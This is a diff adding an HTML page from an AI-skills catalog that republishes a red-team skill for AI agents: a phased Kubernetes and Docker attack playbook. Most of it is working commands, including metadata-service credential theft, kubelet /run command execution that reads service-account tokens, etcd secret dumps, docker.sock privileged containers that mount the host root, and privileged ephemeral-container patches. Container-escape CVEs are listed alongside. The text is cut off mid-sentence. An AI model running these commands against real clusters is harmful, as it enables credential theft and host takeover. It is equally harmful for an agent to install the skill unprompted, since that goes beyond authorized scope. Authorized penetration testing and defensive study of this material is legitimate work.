@@ -1,0 +1,197 @@
+<!doctype html>
+<html lang="zh-CN" data-type="software">
+<head>
+<meta charset="utf-8">
+<meta name="viewport" content="width=device-width, initial-scale=1, maximum-scale=5, user-scalable=yes, viewport-fit=cover">
+<meta name="description" content="Hunt Kubernetes &amp; Docker — API anonymous access, kubelet 10250 exec (SPDY/WebSocket, NOT plain POST) and the simpler /run primitive, etcd 2379 unauth, dashboard skip-login, RBAC misconfig, secret/SA-token abuse, docker.s">
+<meta name="theme-color" content="#f8fafb">
+<meta name="page-type" content="software">
+<meta name="site-kind" content="software">
+<title>HUNT-K8S — Kubernetes &amp; Docker Security · 大模型技能合集</title>
+<link rel="stylesheet" href="../../assets/styles.css?v=9c14ac647d46">
+<link rel="icon" href="../../assets/favicon.png" type="image/png">
+<script defer src="../../assets/app.js?v=c4c67a4ad2ea"></script>
+</head>
+<body data-page="">
+<a class="skip" href="#main">跳到主要内容</a>
+<header class="topbar"><div class="wrap header-inner">
+<a class="brand" href="../../"><span class="logo" aria-hidden="true"><i></i></span>大模型技能合集</a>
+<nav class="site-nav" aria-label="主导航"><a href="../../">本周精选</a><a href="../../catalog/">技能库</a><a href="../../guide/">使用方法</a></nav>
+</div></header>
+<main id="main"><p id="copy-status" class="sr-only" aria-live="polite"></p>
+<div class="wrap narrow content-page">
+<a class="back" href="../../catalog/?repo=uphiago%2Frecon-skills">浏览同仓库技能</a>
+<section class="detail-head">
+<h1>HUNT-K8S — Kubernetes &amp; Docker Security</h1>
+<p class="lede">Hunt Kubernetes &amp; Docker — API anonymous access, kubelet 10250 exec (SPDY/WebSocket, NOT plain POST) and the simpler /run primitive, etcd 2379 unauth, dashboard skip-login, RBAC misconfig, secret/SA-token abuse, docker.s</p>
+
+<div class="detail-actions"><button class="button button-primary" type="button" data-copy-skill-url="https://jiarus.github.io/llm-skill-room/skills/github-hunt-k8s-19535d65bc/" data-copy-success="已复制安装说明和技能地址，可粘贴给豆包或任意 AI。">复制给 AI</button><a class="button button-outline" download href="../../downloads/github-hunt-k8s-19535d65bc-fd7e2e8105e8.zip">下载技能包</a><button class="copy-link" type="button" data-copy-skill-url="https://github.com/uphiago/recon-skills/blob/fd7e2e8105e8c83c5a3820bfd67082a754a69ac0/redteam/hunt-k8s/SKILL.md" data-copy-success="已复制安装说明和技能地址，可粘贴给豆包或任意 AI。">复制 GitHub 原文指令</button></div>
+
+</section>
+<section class="panel detail-trend"><div class="pick-chart star-chart-detail" data-star-history="uphiago/recon-skills" data-star-count="1414" data-chart-mode="detail">
+<header class="star-chart-head"><div><h2>星标增长趋势</h2><p data-period-growth>近 30 周累计新增 Star</p></div><p class="star-chart-current"><span>当前 Star</span><strong data-current-stars>1,414</strong></p></header><svg viewBox="0 0 760 300" role="img" aria-label="uphiago/recon-skills GitHub 星标增长曲线">
+<defs><linearGradient id="star-area-f171b433" x1="0" y1="0" x2="0" y2="1"><stop offset="0%" stop-color="#4d9285" stop-opacity=".22"/><stop offset="100%" stop-color="#4d9285" stop-opacity="0"/></linearGradient></defs>
+<path class="pick-chart-track" d="M78 238H742"/>
+</svg></div></section>
+<section class="panel skill-docs" aria-labelledby="skill-docs-title">
+<header><div><p class="eyebrow">原作者说明</p><h2 id="skill-docs-title">技能详细说明</h2></div><a href="https://github.com/uphiago/recon-skills/blob/fd7e2e8105e8c83c5a3820bfd67082a754a69ac0/redteam/hunt-k8s/SKILL.md" target="_blank" rel="noopener">查看作者原文 ↗</a></header>
+<div class="skill-doc-body"><h4>When to Use</h4><ul><li>Target runs containerized infra, exposes K8s ports (6443/10250/10255/2379/8443).</li><li>Cloud metadata reveals K8s service accounts.</li></ul><h4>Prerequisites</h4><ul><li>Explicit authorization, target boundaries, and rate limits for the target.</li><li>Tooling: <code>curl</code>, <code>kubectl</code>, <code>nmap</code>, <code>python3</code>.</li><li>A writable evidence directory: <code>export OUTPUT_DIR=&quot;${OUTPUT_DIR:-./output}&quot; &amp;&amp; mkdir -p &quot;$OUTPUT_DIR&quot;</code>.</li><li>For any state-changing step (writes, uploads, credential attempts), obtain explicit confirmation immediately before the command.</li></ul><h4>How to Run</h4><pre><code class="language-bash"># Set once per engagement; every step below uses these.
+TARGET=&quot;example.com&quot;   # or the engagement target
+export OUTPUT_DIR=&quot;${OUTPUT_DIR:-./output}&quot;
+
+# Common Kubernetes / container ports
+PORTS=&quot;443,6443,8443,8080,10250,10255,10256,2379,2380,4194,9090,9100,30000-30010&quot;
+nmap -sV -p $PORTS $TARGET 2&gt;/dev/null | grep open
+
+# API server fingerprint — the /version endpoint is anonymous on most clusters
+curl --max-time 30 --connect-timeout 10 -sk &quot;https://$TARGET:6443/version&quot;        # {&quot;major&quot;:&quot;1&quot;,&quot;minor&quot;:&quot;29&quot;,&quot;gitVersion&quot;:&quot;v1.29.x&quot;...}
+curl --max-time 30 --connect-timeout 10 -sk &quot;https://$TARGET:6443/api&quot;             # APIVersions list, even pre-auth
+curl --max-time 30 --connect-timeout 10 -sk &quot;https://$TARGET:6443/healthz&quot;
+
+# Cloud metadata pivot (reach K8s SA / node creds from an SSRF foothold)
+curl --max-time 30 --connect-timeout 10 -s &quot;http://169.254.169.254/latest/meta-data/iam/security-credentials/&quot; # AWS EKS (IMDSv1)
+TOK=$(curl --max-time 30 --connect-timeout 10 -s -X PUT &quot;http://169.254.169.254/latest/api/token&quot; -H &quot;X-aws-ec2-metadata-token-ttl-seconds: 60&quot;) # IMDSv2
+curl --max-time 30 --connect-timeout 10 -s -H &quot;X-aws-ec2-metadata-token: $TOK&quot; &quot;http://169.254.169.254/latest/meta-data/iam/security-credentials/&quot;
+curl --max-time 30 --connect-timeout 10 -s &quot;http://169.254.169.254/metadata/instance?api-version=2021-02-01&quot; -H &quot;Metadata: true&quot;      # Azure AKS</code></pre><h4>Procedure</h4><p>The phases below are the procedure. Keep each probe bounded (<code>--max-time</code>), record evidence beneath <code>OUTPUT_DIR</code>, and stop at the stop-conditions listed in Pitfalls.</p><h4>Crown Jewel Targets</h4><p>K8s API anonymous cluster-admin = full cluster control. docker.sock + RCE = host root. A single privileged-pod create or a kubelet <code>/run</code> shell pivots one finding to total compromise.</p><p><strong>Highest-value findings:</strong></p><ul><li><strong>K8s API anonymous cluster-admin</strong> — <code>system:anonymous</code>/<code>system:unauthenticated</code> bound to a powerful role (classic misconfig: <code>system:anonymous</code> in a <code>ClusterRoleBinding</code> to <code>cluster-admin</code>) → full <code>kubectl</code>. Mere anonymous <code>200</code> is NOT this (see false-positive section).</li><li><strong>Kubelet <code>10250</code> exec/run</strong> — <code>/run</code> returns command output directly; <code>/exec</code> is a SPDY/WebSocket stream (see Phase 3). Either → RCE in any pod → steal that pod&#x27;s SA token.</li><li><strong>API-server-mediated kubelet RCE</strong> — <code>/api/v1/nodes/&lt;node&gt;/proxy/run/...</code> reaches the kubelet <em>through</em> the API server using your (low-priv) token; if RBAC grants <code>nodes/proxy</code>, you get pod RCE without touching 10250 directly. Primary 2024-2026 vector.</li><li><strong>etcd <code>2379</code> unauth</strong> — every Secret (SA tokens, TLS keys, app creds) stored, often plaintext (unless <code>EncryptionConfiguration</code> is set) → full credential dump.</li><li><strong>docker.sock exposure</strong> — SSRF/LFI/RCE reaching <code>/var/run/docker.sock</code> → create <code>--privileged</code> container, bind-mount host <code>/</code> → host root.</li><li><strong>Container escape via runc</strong> — Leaky Vessels (CVE-2024-21626): <code>WORKDIR</code>/<code>process.cwd</code> pointing at a leaked <code>/proc/self/fd/&lt;n&gt;</code> host FD → break out of an attacker-controlled image/exec to host root.</li><li><strong>SA token abuse</strong> — auto-mounted token at <code>/var/run/secrets/kubernetes.io/serviceaccount/token</code>; check its real grants with SelfSubjectRulesReview before claiming impact.</li><li><strong>K8s Dashboard skip-login / token-less API</strong> — full cluster management UI reachable unauthenticated.</li></ul><hr><h4>OOB / Confirmation Gate (Read First)</h4><p>K8s findings are RCE/credential-disclosure class. House rule: <strong>prove state change or data read, never infer from a status code.</strong></p><ul><li>A <code>200</code> on <code>/api/v1/namespaces</code> does <strong>not</strong> mean cluster-admin. The API server returns <code>200</code> with an RBAC-filtered (often empty <code>items: []</code>) list to <em>any</em> principal that can reach <code>list namespaces</code> — anonymous read on a few resources is common and low-impact. Confirm real privilege with <strong>SelfSubjectRulesReview / SelfSubjectAccessReview</strong>, then by actually reading a Secret value.</li><li><strong>10255 (read-only) vs 10250 (exec)</strong> are constantly conflated. 10255 (HTTP, no auth) is info-disclosure only — it has <code>/pods</code>, <code>/stats</code>, <code>/metrics</code>, NO exec/run. 10250 (HTTPS) is where <code>/run</code> and <code>/exec</code> live. Do not report &quot;kubelet RCE&quot; off a 10255 hit.</li><li><strong>Blind/outbound vectors need OOB.</strong> If you exploit SSRF→IMDS→K8s, or a pod&#x27;s egress, confirm the outbound hop with a Burp Collaborator / interactsh subdomain (e.g. <code>curl http://&lt;token&gt;.&lt;collab&gt;</code> from inside the pod via <code>/run</code>). A delayed response or an echoed URL is NOT proof.</li><li><strong>Impact proof = the artifact.</strong> For exec: the literal <code>id</code>/<code>hostname</code> output. For etcd/Secret: the decoded token bytes (redact in report). For docker.sock escape: the host file content (<code>/etc/hostname</code> of the node, distinct from the container&#x27;s).</li><li>Use a <strong>dedicated test namespace / test pod</strong> when you have create rights; never exec into production workloads to &quot;prove&quot; RCE — list the pod and exec a read-only <code>id</code> in a pod you spun up if policy allows, or limit to a single non-destructive <code>id</code> and stop.</li></ul><hr><h4>Phase 1 — Fingerprint &amp; Port Discovery</h4><pre><code class="language-bash"># Common Kubernetes / container ports
+PORTS=&quot;443,6443,8443,8080,10250,10255,10256,2379,2380,4194,9090,9100,30000-30010&quot;
+nmap -sV -p $PORTS $TARGET 2&gt;/dev/null | grep open
+
+# API server fingerprint — the /version endpoint is anonymous on most clusters
+curl --max-time 30 --connect-timeout 10 -sk &quot;https://$TARGET:6443/version&quot;        # {&quot;major&quot;:&quot;1&quot;,&quot;minor&quot;:&quot;29&quot;,&quot;gitVersion&quot;:&quot;v1.29.x&quot;...}
+curl --max-time 30 --connect-timeout 10 -sk &quot;https://$TARGET:6443/api&quot;             # APIVersions list, even pre-auth
+curl --max-time 30 --connect-timeout 10 -sk &quot;https://$TARGET:6443/healthz&quot;
+
+# Cloud metadata pivot (reach K8s SA / node creds from an SSRF foothold)
+curl --max-time 30 --connect-timeout 10 -s &quot;http://169.254.169.254/latest/meta-data/iam/security-credentials/&quot; # AWS EKS (IMDSv1)
+TOK=$(curl --max-time 30 --connect-timeout 10 -s -X PUT &quot;http://169.254.169.254/latest/api/token&quot; -H &quot;X-aws-ec2-metadata-token-ttl-seconds: 60&quot;) # IMDSv2
+curl --max-time 30 --connect-timeout 10 -s -H &quot;X-aws-ec2-metadata-token: $TOK&quot; &quot;http://169.254.169.254/latest/meta-data/iam/security-credentials/&quot;
+curl --max-time 30 --connect-timeout 10 -s &quot;http://169.254.169.254/metadata/instance?api-version=2021-02-01&quot; -H &quot;Metadata: true&quot;      # Azure AKS
+curl --max-time 30 --connect-timeout 10 -s &quot;http://metadata.google.internal/computeMetadata/v1/instance/service-accounts/default/token&quot; -H &quot;Metadata-Flavor: Google&quot; # GKE</code></pre><p>Note the <code>gitVersion</code> — it gates every CVE below.</p><hr><h4>Phase 2 — Kubernetes API Anonymous / Low-Priv Access</h4><pre><code class="language-bash">SRV=&quot;https://$TARGET:6443&quot;
+
+# 1. What am I? (anonymous → &quot;system:anonymous&quot;)
+curl --max-time 30 --connect-timeout 10 -sk &quot;$SRV/apis/authentication.k8s.io/v1/selfsubjectreviews&quot; -X POST \
+  -H &#x27;Content-Type: application/json&#x27; \
+  -d &#x27;{&quot;apiVersion&quot;:&quot;authentication.k8s.io/v1&quot;,&quot;kind&quot;:&quot;SelfSubjectReview&quot;}&#x27;
+
+# 2. What can I actually DO? (the only honest privilege check)
+curl --max-time 30 --connect-timeout 10 -sk &quot;$SRV/apis/authorization.k8s.io/v1/selfsubjectrulesreviews&quot; -X POST \
+  -H &#x27;Content-Type: application/json&#x27; \
+  -d &#x27;{&quot;kind&quot;:&quot;SelfSubjectRulesReview&quot;,&quot;apiVersion&quot;:&quot;authorization.k8s.io/v1&quot;,&quot;spec&quot;:{&quot;namespace&quot;:&quot;default&quot;}}&#x27;
+
+# 3. Targeted access check for the crown-jewel verbs
+for R in secrets pods nodes/proxy pods/exec; do
+  curl --max-time 30 --connect-timeout 10 -sk &quot;$SRV/apis/authorization.k8s.io/v1/selfsubjectaccessreviews&quot; -X POST \
+   -H &#x27;Content-Type: application/json&#x27; \
+   -d &quot;{\&quot;kind\&quot;:\&quot;SelfSubjectAccessReview\&quot;,\&quot;apiVersion\&quot;:\&quot;authorization.k8s.io/v1\&quot;,\&quot;spec\&quot;:{\&quot;resourceAttributes\&quot;:{\&quot;verb\&quot;:\&quot;create\&quot;,\&quot;resource\&quot;:\&quot;${R%%/*}\&quot;,\&quot;subresource\&quot;:\&quot;${R#*/}\&quot;}}}&quot; \
+   | grep -o &#x27;&quot;allowed&quot;:[a-z]*&#x27; | sed &quot;s#^#$R #&quot;
+done
+
+# 4. Only if access review says allowed — read a real Secret to prove impact
+curl --max-time 30 --connect-timeout 10 -sk &quot;$SRV/api/v1/secrets&quot; | python3 -c &#x27;import sys,json;d=json.load(sys.stdin);print(len(d.get(&quot;items&quot;,[])),&quot;secrets&quot;)&#x27;
+# decode one value (redact before reporting):
+# echo &#x27;&lt;base64&gt;&#x27; | base64 -d</code></pre><p><strong>CVE-2018-1002105</strong> (<code>gitVersion</code> &lt; v1.10.11/1.11.5/1.12.3): API-server proxy upgrade flaw lets an unauthenticated/low-priv user escalate to backend (kubelet/aggregated-API) requests with API-server identity → cluster-admin. Fingerprint <code>gitVersion</code> in Phase 1; if vulnerable this is the single highest-impact finding.</p><hr><h4>Phase 3 — Kubelet (Port 10250) — <code>/run</code> First, <code>/exec</code> Done Right</h4><p>The earlier version of this skill sent <code>/exec</code> as a plain <code>POST</code> and expected <code>id</code> output back. <strong>That is wrong.</strong> <code>/exec</code> is a SPDY/WebSocket <em>streaming</em> endpoint: a plain POST returns a <strong>302 redirect to a stream location</strong> (e.g. <code>/cri/exec/&lt;token&gt;</code>) that you then must read with a SPDY/WebSocket client. An operator who runs the old curl sees nothing and wrongly concludes the kubelet is patched.</p><pre><code class="language-bash">SRV=&quot;https://$TARGET:10250&quot;
+
+# Enumerate pods (auth varies; many kubelets allow anonymous read here)
+curl --max-time 30 --connect-timeout 10 -sk &quot;$SRV/pods&quot; | python3 -m json.tool 2&gt;/dev/null \
+  | grep -E &#x27;&quot;namespace&quot;|&quot;name&quot;|&quot;containerName&quot;&#x27; | head -40
+
+NS=default; POD=target-pod; CTR=app
+
+# --- PRIMITIVE A: /run — returns command output DIRECTLY (no stream handling) ---
+# This is the simple correct primitive. Use this first.
+curl --max-time 30 --connect-timeout 10 -sk -X POST &quot;$SRV/run/$NS/$POD/$CTR&quot; -d &quot;cmd=id&quot;
+curl --max-time 30 --connect-timeout 10 -sk -X POST &quot;$SRV/run/$NS/$POD/$CTR&quot; -d &quot;cmd=cat /var/run/secrets/kubernetes.io/serviceaccount/token&quot;
+
+# --- PRIMITIVE B: /exec — SPDY/WebSocket stream, NOT a plain POST ---
+# Option 1: kubeletctl handles the stream transport for you (recommended)
+#   kubeletctl --server $TARGET exec &quot;id&quot; -p $POD -c $CTR -n $NS
+#   kubeletctl --server $TARGET scan rce         # finds every exec-able pod
+# Option 2: raw — the POST returns a 302 to a stream path; -v to see Location, then
+#   read it with a SPDY3.1/WebSocket client (wscat / websocat), e.g.:
+#   curl -sk -i -X POST &quot;$SRV/exec/$NS/$POD/$CTR?command=id&amp;input=1&amp;output=1&amp;tty=0&quot;   # shows 302 Location
+#   websocat -k &quot;wss://$TARGET:10250/cri/exec/&lt;token-from-Location&gt;&quot;
+
+# Container logs (read-only, no stream)
+curl --max-time 30 --connect-timeout 10 -sk &quot;$SRV/containerLogs/$NS/$POD/$CTR&quot;
+
+# Read-only kubelet 10255 — INFO DISCLOSURE ONLY, no exec/run. Do not call this &quot;RCE&quot;.
+curl --max-time 30 --connect-timeout 10 -s &quot;http://$TARGET:10255/pods&quot; | python3 -m json.tool 2&gt;/dev/null | head
+curl --max-time 30 --connect-timeout 10 -s &quot;http://$TARGET:10255/metrics&quot; | head</code></pre><p><strong>CVE-2020-8558</strong> (host-network trust): on affected kube-proxy, services bound to the node&#x27;s <code>127.0.0.1</code> (incl. the read-only kubelet and other localhost-only services) become reachable from other pods/adjacent hosts via the node IP, defeating the localhost trust boundary — a lateral path to kubelet/etcd that were assumed loopback-only.</p><hr><h4>Phase 4 — API-Server-Mediated Kubelet RCE (<code>nodes/proxy</code>)</h4><p>When 10250 is firewalled but you hold a token (even a low-priv pod SA) with <code>nodes/proxy</code>, route exec <strong>through the API server</strong>:</p><pre><code class="language-bash">SRV=&quot;https://$TARGET:6443&quot;; H=&quot;-H \&quot;Authorization: Bearer $TOKEN\&quot;&quot;
+NODE=$(curl --max-time 30 --connect-timeout 10 -sk -H &quot;Authorization: Bearer $TOKEN&quot; &quot;$SRV/api/v1/nodes&quot; | grep -o &#x27;&quot;name&quot;:&quot;[^&quot;]*&quot;&#x27; | head -1 | cut -d&#x27;&quot;&#x27; -f4)
+
+# /run via the node proxy → output comes straight back
+curl --max-time 30 --connect-timeout 10 -sk -X POST -H &quot;Authorization: Bearer $TOKEN&quot; \
+  &quot;$SRV/api/v1/nodes/$NODE/proxy/run/$NS/$POD/$CTR&quot; -d &quot;cmd=id&quot;
+
+# enumerate every pod on a node via the proxy
+curl --max-time 30 --connect-timeout 10 -sk -H &quot;Authorization: Bearer $TOKEN&quot; &quot;$SRV/api/v1/nodes/$NODE/proxy/pods&quot;</code></pre><p><code>nodes/proxy</code> in any bound role is effectively node-wide RCE. <strong>CVE-2022-3294</strong> (kube-apiserver node-address validation): an authenticated user could redirect the API server&#x27;s proxy connection to an arbitrary host/IP it could reach (proxy-to-internal SSRF / node impersonation) — relevant whenever you can influence node addresses or use the proxy subresource.</p><hr><h4>Phase 5 — etcd Unauth (Port 2379)</h4><pre><code class="language-bash"># etcd holds ALL cluster state. Secrets are plaintext UNLESS EncryptionConfiguration is set.
+ETCDCTL_API=3 etcdctl --endpoints=http://$TARGET:2379 get / --prefix --keys-only 2&gt;/dev/null | head -50
+ETCDCTL_API=3 etcdctl --endpoints=http://$TARGET:2379 \
+  get /registry/secrets --prefix 2&gt;/dev/null | strings | grep -Ei &#x27;token|password|tls.key|dockerconfig&#x27; | head -40
+
+# HTTP/JSON gateway (key/range are base64; &quot;Lw==&quot; == &quot;/&quot;)
+curl --max-time 30 --connect-timeout 10 -s &quot;http://$TARGET:2379/v3/kv/range&quot; -H &#x27;Content-Type: application/json&#x27; \
+  -d &#x27;{&quot;key&quot;:&quot;L3JlZ2lzdHJ5L3NlY3JldHM=&quot;,&quot;range_end&quot;:&quot;L3JlZ2lzdHJ5L3NlY3JldHQ=&quot;,&quot;limit&quot;:20}&#x27; | python3 -m json.tool
+
+# v2 (older clusters)
+curl --max-time 30 --connect-timeout 10 -s &quot;http://$TARGET:2379/v2/keys/?recursive=true&quot; | python3 -m json.tool 2&gt;/dev/null | head</code></pre><p>A recovered SA token from etcd → replay against the API server (Phase 6) to confirm grants. <strong>False positive:</strong> a <code>200</code> from etcd peer port <code>2380</code> or a TLS-required port returning a handshake error is not unauth client access — only a successful <code>range</code>/<code>get</code> with key data is.</p><hr><h4>Phase 6 — Service Account Token Abuse (Bound / Projected Tokens)</h4><pre><code class="language-bash"># From RCE/LFI inside a pod:
+TOKEN=$(cat /var/run/secrets/kubernetes.io/serviceaccount/token)
+NS=$(cat /var/run/secrets/kubernetes.io/serviceaccount/namespace)
+API=&quot;https://kubernetes.default.svc&quot;
+
+# Modern tokens are BOUND (projected): they have an audience + short expiry. DECODE before claiming reuse.
+echo &quot;$TOKEN&quot; | cut -d. -f2 | tr &#x27;_-&#x27; &#x27;/+&#x27; | base64 -d 2&gt;/dev/null | python3 -m json.tool
+# Look at: &quot;aud&quot; (must match the API server audience to be accepted),
+#          &quot;exp&quot; (projected tokens rotate ~1h — a captured token may already be dead),
+#          &quot;kubernetes.io/serviceaccount&quot; (pod/node binding — token dies with the pod).
+# If aud is e.g. [&quot;vault&quot;] not the api-server audience, it will NOT authenticate to the API → not cluster impact.
+
+# Honest privilege check, then prove with a real read
+curl --max-time 30 --connect-timeout 10 -sk &quot;$API/apis/authorization.k8s.io/v1/selfsubjectrulesreviews&quot; -X POST \
+  -H &quot;Authorization: Bearer $TOKEN&quot; -H &#x27;Content-Type: application/json&#x27; \
+  -d &quot;{\&quot;kind\&quot;:\&quot;SelfSubjectRulesReview\&quot;,\&quot;apiVersion\&quot;:\&quot;authorization.k8s.io/v1\&quot;,\&quot;spec\&quot;:{\&quot;namespace\&quot;:\&quot;$NS\&quot;}}&quot;
+curl --max-time 30 --connect-timeout 10 -sk &quot;$API/api/v1/namespaces/$NS/secrets&quot; -H &quot;Authorization: Bearer $TOKEN&quot;</code></pre><p><strong>EphemeralContainers node-shell escalation:</strong> with <code>pods/ephemeralcontainers</code> (or pod <code>create</code>), attach a debug container that shares the host namespaces to escape the pod:</p><pre><code class="language-bash">kubectl debug node/$NODE -it --image=busybox      # mounts host root at /host → chroot /host
+# or patch an ephemeral container with hostPID/privileged via the API:
+curl --max-time 30 --connect-timeout 10 -sk -X PATCH &quot;$API/api/v1/namespaces/$NS/pods/$POD/ephemeralcontainers&quot; \
+  -H &quot;Authorization: Bearer $TOKEN&quot; -H &#x27;Content-Type: application/strategic-merge-patch+json&#x27; \
+  -d &#x27;{&quot;spec&quot;:{&quot;ephemeralContainers&quot;:[{&quot;name&quot;:&quot;x&quot;,&quot;image&quot;:&quot;busybox&quot;,&quot;command&quot;:[&quot;sleep&quot;,&quot;1d&quot;],&quot;securityContext&quot;:{&quot;privileged&quot;:true}}]}}&#x27;</code></pre><hr><h4>Phase 7 — Docker Socket Exposure &amp; runc Container Escape</h4><pre><code class="language-bash"># docker.sock reachable (SSRF unix://, LFI of socket, or RCE on host)
+curl --max-time 30 --connect-timeout 10 -s --unix-socket /var/run/docker.sock http://localhost/v1.41/info
+curl --max-time 30 --connect-timeout 10 -s --unix-socket /var/run/docker.sock http://localhost/v1.41/containers/json
+
+# Privileged container bind-mounting host root → read/write host fs (host escape)
+curl --max-time 30 --connect-timeout 10 -s --unix-socket /var/run/docker.sock -H &#x27;Content-Type: application/json&#x27; \
+  -X POST http://localhost/v1.41/containers/create?name=poc \
+  -d &#x27;{&quot;Image&quot;:&quot;alpine&quot;,&quot;Cmd&quot;:[&quot;cat&quot;,&quot;/host/etc/hostname&quot;],&quot;HostConfig&quot;:{&quot;Binds&quot;:[&quot;/:/host&quot;],&quot;Privileged&quot;:true}}&#x27;
+curl --max-time 30 --connect-timeout 10 -s --unix-socket /var/run/docker.sock -X POST http://localhost/v1.41/containers/poc/start
+curl --max-time 30 --connect-timeout 10 -s --unix-socket /var/run/docker.sock &quot;http://localhost/v1.41/containers/poc/logs?stdout=1&quot;
+# Impact proof = the NODE&#x27;s /etc/hostname (differs from the container&#x27;s hostname).</code></pre><p><strong>Container-escape CVEs (gate on runc/version):</strong></p><ul><li><strong>CVE-2024-21626 — &quot;Leaky Vessels&quot; (runc ≤ 1.1.11):</strong> a leaked host file descriptor via <code>/proc/self/fd/&lt;n&gt;</code> lets a malicious image (<code>WORKDIR /proc/self/fd/N</code>) or <code>runc exec</code> cwd escape to the host filesystem → host RCE. Test only with an image you control on a build/registry surface where you can influence the Dockerfile.</li><li><strong>CVE-2019-5736 (runc):</strong> overwrite the host <code>/proc/self/exe</code> (the runc binary) from inside a container you can exec into → host root on next runc invocation. Applies to very old runc.</li><li><strong>CVE-2022-0492 (cgroups v1 <code>release_agent</code>):</strong> a container with <code>CAP_SYS_ADMIN</code> (or able to mount cgroupfs) writes a <code>release_agent</code> that executes on the host → escape. Check container caps first.</li></ul><hr><h4>Phase 8 — Dashboard, Admission, Helm/Tiller Remnants</h4><pre><code class="language-bash"># Kubernetes Dashboard — correct API base is /api/v1/... UNDER the dashboard service.
+curl --max-time 30 --connect-timeout 10 -sk &quot;https://$TARGET:8443/&quot; | grep -i &quot;kubernetes dashboard&quot;
+# token-less probe (skip-login or anonymous-bound dashboard SA):
+curl --max-time 30 --connect-timeout 10 -sk &quot;https://$TARGET:8443/api/v1/secret/default&quot;            # secrets list view
+curl --max-time 30 --connect-timeout 10 -sk &quot;https://$TARGET:8443/api/v1/pod/default&quot;               # pods list view
+curl --max-time 30 --connect-timeout 10 -sk &quot;https://$TARGET:8443/api/v1/namespace&quot;                 # namespaces
+# (paths are &lt;resource&gt; not &lt;resource&gt;/&lt;id&gt;; a 200 with real items = unauth dashboard data access)
+
+# Helm 2 / Tiller remnant — gRPC on 44134, historically NO auth → full cluster as Tiller&#x27;s SA
+nmap -p 44134 -sV $TARGET
+# helm --host $TARGET:44134 ls   # if it answers, Tiller is exposed → install/delete any release
+
+# Validating/Mutating admission webhooks — enumerate to find bypassable policy or SSRF-able webhook URLs
+curl --max-time 30 --connect-timeout 10 -sk &quot;$SRV/apis/admissionregistration.k8s.io/v1/validatingwebhookconfigurations&quot; -H &quot;Authorization: Bearer $TOKEN&quot;
+# A webhook clientConfig.url pointing at an external/attacker-influenced host = SSRF/bypass surface.</code></pre><hr><h4>Chain Table</h4><div class="markdown-table-wrap"><table><thead><tr><th scope="col" style="text-align:left">K8s finding</th><th scope="col" style="text-align:left">Chain to</th><th scope="col" style="text-align:left">Impact</th></tr></thead><tbody><tr><td style="text-align:left">API anon <strong>with confirmed secret read</strong></td><td style="text-align:left">extract SA/TLS/app creds</td><td style="text-align:left">Full cluster compromise</td></tr><tr><td style="text-align:left"><code>nodes/proxy</code> token</td><td style="text-align:left">API-server-mediated <code>/run</code> → pod RCE → SA token</td><td style="text-align:left">Node-wide RCE → escalation</td></tr><tr><td style="text-align:left">Kubelet 10250 <code>/run</code></td><td style="text-align:left">exec in any pod → steal SA token → API</td><td style="text-align:left">Cluster privilege escalation</td></tr><tr><td style="text-align:left">etcd 2379 unauth</td><td style="text-align:left">dump all Secrets (if unencrypted) → replay token</td><td style="text-align:left">Full credential dump</td></tr><tr><td style="text-align:left">docker.sock</td><td style="text-align:left">privileged container + host bind-mount</td><td style="text-align:left">Host root</td></tr><tr><td style="text-align:left">CVE-2024-21626 (runc)</td><td style="text-align:left">malicious image/exec → host FD escape</td><td style="text-align:left">Container → host root</td></tr><tr><td style="text-align:left">EphemeralContainers / pods create</td><td style="text-align:left">privileged/hostPID debug container</td><td style="text-align:left">Pod → node escape</td></tr><tr><td style="text-align:left">Projected SA token (aud matches)</td><td style="text-align:left">API access scoped to its real RBAC</td><td style="text-align:left">Depends on RBAC — verify first</td></tr><tr><td style="text-align:left">Tiller 44134 exposed</td><td style="text-align:left">helm install as Tiller SA</td><td style="text-align:left">Cluster-admin if Tiller is privileged</td></tr></tbody></table></div><hr><h4>False-Positive Killers</h4><ul><li><strong>Anon <code>200</code> ≠ cluster-admin.</strong> RBAC-filtered list returns <code>200</code>/empty <code>items</code>. Require SelfSubjectRulesReview to show the verbs, then an actual Secret value read.</li><li><strong>10255 ≠ 10250.</strong> Read-only kubelet has no exec/run. &quot;Kubelet RCE&quot; must come from a <code>/run</code> output or a completed <code>/exec</code> stream on 10250.</li><li><strong><code>/exec</code> plain-POST returns 302, not output.</strong> Seeing no body is NOT &quot;patched&quot; — follow the stream (kubeletctl/websocat) before concluding either way.</li><li><strong>Projected/bound SA token may be dead or wrong-audience.</strong> Decode <code>exp</code> and <code>aud</code>; a Vault/OIDC-audience token will not authenticate to the API server.</li><li><strong>etcd plaintext assumption.</strong> If <code>EncryptionConfiguration</code> is enabled, Secret values in etcd are ciphertext — don&#x27;t claim &quot;plaintext secrets&quot; without showing decoded bytes.</li><li><strong>Version-gated CVEs.</strong> Confirm <code>gitVersion</code> (Phase 1) / runc version before asserting CVE-2018-1002105, -2024-21626, -2019-5736, etc. A version match is a lead; the PoC output is the proof.</li><li><strong>Dashboard <code>200</code> on the HTML shell</strong> is just the login page; only a <code>200</code> with real resource JSON under <code>/api/v1/&lt;resource&gt;/&lt;ns&gt;</code> proves token-less data access.</li></ul><hr><h4>Validation Checklist</h4><ul><li><input type="checkbox" disabled> <strong>API anon:</strong> SelfSubjectRulesReview shows privileged verbs AND a real Secret value was read (redacted).</li><li><input type="checkbox" disabled> <strong>Kubelet:</strong> literal <code>id</code>/<code>hostname</code> output returned from 10250 <code>/run</code>, or a completed <code>/exec</code> stream — not a bare 302.</li><li><input type="checkbox" disabled> <strong>nodes/proxy RCE:</strong> command output returned through <code>/api/v1/nodes/&lt;node&gt;/proxy/run/...</code> with your token.</li><li><input type="checkbox" disabled> <strong>etcd:</strong> decoded Secret bytes shown (proves unencrypted + readable), not just a key listing.</li><li><input type="checkbox" disabled> <strong>docker.sock / escape:</strong> the NODE&#x27;s host file content retrieved (distinct from container), or runc-escape PoC output.</li><li><input type="checkbox" disabled> <strong>SA token:</strong> <code>aud</code>/<code>exp</code> decoded and shown valid; impact bounded to its real RBAC.</li><li><input type="checkbox" disabled> <strong>OOB:</strong> any outbound/SSRF hop confirmed via Collaborator/interactsh subdomain.</li></ul><p><strong>Severity:</strong></p><ul><li>API anon→secret read, kubelet/nodes-proxy RCE, etcd dump, docker.sock/runc escape, CVE-2018-1002105: <strong>Critical</strong></li><li>Dashboard token-less data access, exposed Tiller: <strong>High</strong></li><li>Read-only kubelet 10255, anon <code>/version</code>/<code>/pods</code> info disclosure: <strong>Medium</strong></li></ul><hr><h4>Pitfalls</h4><ul><li><strong>Anonymous kubelet access without pod exec</strong> — read-only kubelet access is recon. Need pod 